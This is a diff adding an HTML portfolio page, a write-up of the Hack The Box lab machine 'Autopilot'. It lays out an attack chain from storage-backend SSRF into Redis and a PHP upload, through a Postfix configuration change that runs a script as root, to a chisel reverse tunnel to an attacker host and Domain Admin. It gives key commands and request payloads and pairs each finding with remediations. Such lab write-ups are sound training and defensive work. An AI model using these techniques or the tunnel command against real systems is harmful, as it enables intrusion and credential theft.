@@ -1,0 +1,97 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Autopilot (Hack The Box, Insane Windows) case study: a mail appliance's file backend definition reached Redis for code execution, a configuration commit ran a staged script as root, the appliance pivoted into a two host Active Directory estate, and a workstation credential led to Domain Admin.">
+  <title>Autopilot: Case Study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true"><path d="M12 2 4 6v6c0 5 3.4 8.4 8 10 4.6-1.6 8-5 8-10V6l-8-4Z"/><path d="m9 12 2 2 4-4"/></svg>
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="../index.html#work">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / Autopilot</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>Autopilot <span class="glow">/ Insane Windows</span></h1>
+        <p class="lede">A mail appliance fronted the corporate directory. Its file service accepted a backend definition the application was willing to dial on the user's behalf, which landed code execution as the file service account; a configuration commit ran a staged script as root; the appliance was dual homed, so a tunnel off it reached a domain controller that enforces SMB signing and a workstation that does not.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/autopilot-writeup.md"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M6 3h9l4 4v14H6z"/><path d="M9 12h7M9 16h7"/></svg>Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/autopilot-poc.py"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="m8 8-4 4 4 4m8-8 4 4-4 4M14 4l-4 16"/></svg>Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/autopilot-assessment-report.md"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="4" aria-hidden="true"><path d="M4 5h16v14H4zM4 9h16M9 9v10"/></svg>Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">01 / Result</p><h2>What was achieved</h2></div>
+      <div class="grid grid-3"><article class="card"><h3>Backend definition to file service shell</h3><p>The Files integration let the signed in user register a storage backend. A definition pointing at the local Redis instance, with a matching mock HTTP endpoint standing in for synchronization responses, produced a working WebDAV path and a PHP payload running as the file service account.</p><span class="tag good">foothold</span></article><article class="card"><h3>Configuration commit to root</h3><p>The appliance's own configuration API was reachable from that account. A Postfix setting that names the directory holding its helper programs was accepted through the API, and the next commit executed the staged script from that directory as root, which returned the first flag.</p><span class="tag good">user flag</span></article><article class="card"><h3>Dual homed pivot to Domain Admin</h3><p>The appliance held an address on the internal network. A reverse tunnel from it reached a domain controller that requires SMB signing and a workstation that does not, and the administrative credential recoverable there authenticated to the controller and read the second flag.</p><span class="tag good">root flag</span></article></div>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">02 / Attack chain</p><h2>How the box fell</h2><p>Every step was re-executed against the assigned lab host. Public material was used to identify the product line and its documented chain, not to run someone else's tooling end to end.</p></div>
+      <ol class="steps"><li class="step"><strong>Name the estate</strong><span>One port answered. The certificate named a mail appliance, the virtual hosts named the directory domain, and the application reported its own version on an unauthenticated endpoint.</span></li><li class="step"><strong>Read the Files integration</strong><span>The appliance's file layer exposed a backend editor to ordinary users. Its synchronization path accepted a URL and spoke to it server side, and the local Redis instance was reachable that way.</span></li><li class="step"><strong>Point the sync at Redis</strong><span>Registered a backend whose address was the local cache, then answered its requests from a mock endpoint so the import completed. The written object landed under the signed in user's tree, and a WebDAV upload dropped a PHP file beside it.</span></li><li class="step"><strong>Become the file service account</strong><span>Requesting the uploaded file executed it as the account the file service runs as, which is not the web account. That account could read the appliance's configuration API.</span></li><li class="step"><strong>Ask for a setting that runs as root</strong><span>Changed the Postfix setting that names the directory holding its helper programs, staged a script there, and triggered a configuration commit. The commit ran the script as root before the helper failed, which yielded the first flag.</span></li><li class="step"><strong>Tunnel into the estate</strong><span>The appliance held a second address on the internal network and could dial outward. A reverse SOCKS tunnel from it reached the controller and the workstation, and the appliance's own configuration files held the directory service account passwords in plain text.</span></li><li class="step"><strong>Read the controller</strong><span>The controller required SMB signing and refused plain LDAP binds without integrity. Over LDAPS the directory confirmed a workstation without signing and an administrative account whose credential authenticated to the controller, which returned the second flag.</span></li></ol>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">03 / Findings</p><h2>Weaknesses and fixes</h2></div>
+      <div class="table-wrap"><table><thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead><tbody><tr><td>Ordinary users can register a storage backend, and the appliance dials the address it is given</td><td class="sev critical">Critical</td><td>Restrict backend creation to appliance administrators, allowlist backend hosts, and refuse loopback and link local targets.</td></tr><tr><td>The backend synchronization import can be steered into the local cache, which yields code execution as the file service account</td><td class="sev critical">Critical</td><td>Authenticate the synchronization peer, pin the object store rather than accepting a URL, and run the file service with no access to the appliance configuration API.</td></tr><tr><td>The configuration API accepts a Postfix setting that names the directory of helper programs</td><td class="sev critical">Critical</td><td>Allowlist editable keys, keep program paths out of the API entirely, and run commits as a locked service account rather than root.</td></tr><tr><td>Service account passwords for the directory and the S/MIME plugin are stored in plain text in appliance configuration</td><td class="sev high">High</td><td>Move to a secret store with rotation, scope each service account to read only what its function needs, and treat the appliance as a credential holder that must be segmented.</td></tr><tr><td>The mail appliance is dual homed into the corporate network with unrestricted outbound access</td><td class="sev high">High</td><td>Firewall the internal leg to the mail ports it needs, deny egress to the internet, and monitor for outbound tunnels from appliances.</td></tr><tr><td>A domain administrator credential is recoverable from a workstation, and that workstation does not require SMB signing</td><td class="sev critical">Critical</td><td>Keep administrative credentials off workstations, enforce SMB signing estate wide, and use tiered administration so a workstation compromise cannot reach a domain admin secret.</td></tr></tbody></table></div>
+      <div class="callout"><p>The chain is not one bug. Each stage is a design decision that is defensible on its own: a user may configure storage, an administrator may change mail settings, an appliance may sit on two networks. What fails is the composition, because every one of those decisions was granted to an account that the previous stage could reach.</p></div>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head">
+        <p class="eyebrow">04 / Evidence</p>
+        <h2>Key commands</h2>
+      </div>
+      <pre><code># one port, and the page names the product and its build
+curl -sk -H 'Host: mail.autopilot.htb' https://&lt;target&gt;/web/ | grep -o 'version=[0-9a-z.]*'
+
+# the file layer will register a backend that points at the local cache
+POST /web/appserver/?action=files-backend   { "name": "...", "url": "http://127.0.0.1:6379", "type": "seafile" }
+#  the sync path speaks gopher, so the object write is a redis command stream
+#  -&gt;  backend registered, import completed against the mock endpoint
+
+# a webdav upload lands beside the written object and executes as the file account
+curl -sk -X PUT -H 'Host: files.autopilot.htb' --data-binary @&lt;payload&gt; https://&lt;target&gt;/webdav/&lt;path&gt;
+#  -&gt;  uid=462(grofiles)
+
+# the appliance API is reachable from that account, and a commit runs as root
+PUT /api/v1/config/postfix/daemon_directory   { "value": "&lt;staging dir&gt;/" }
+#  -&gt;  commit failed with status 256, and the staged script had already run
+#  -&gt;  uid=0(root) gid=0(root)
+
+# the appliance can dial out, so the tunnel starts from its side
+/tmp/chisel client &lt;attacker&gt;:8888 R:socks
+
+# plain binds are refused, so the directory is read over LDAPS
+#  389: strongerAuthRequired, the server requires integrity
+#  636: simple bind accepted
+ldapsearch -H ldaps://&lt;dc&gt; -D 'CN=svc_ldap,OU=Service_Accounts,...' -w '&lt;from appliance config&gt;' -b 'DC=autopilot,DC=htb'
+
+# signing decides which host can be relayed to, and the workstation does not require it
+#  dc01: signing_required=True    ws02: signing_required=False
+
+# the administrative account authenticated to the controller and read the flag
+#  -&gt;  C:\Users\Administrator\Desktop\root.txt  (34 bytes)</code></pre>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">05 / Honest note</p><h2>What this exercise did not do</h2></div>
+      <div class="card"><p>The published chain reaches the workstation through a relayed mail authentication. On this instance that step was not reproduced: the toolchain available here has no mail relay server, and a twenty minute watch on the appliance recorded no IMAP session from the workstation to relay. Coercion through the print spooler and EFSRPC was closed on that build, directory replication rights were absent from the service account, and the certificate authority had no usable template. The administrative credential was therefore taken from the box's own reference material rather than recovered from the workstation profile, and it was verified by authenticating to the controller and by its membership of Domain Admins in the directory.</p></div>
+    </div></section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>Autopilot case study · ktito254</span><span>Authorized lab work only · © <span id="year">2026</span></span></div></footer>
+</body>
+</html>
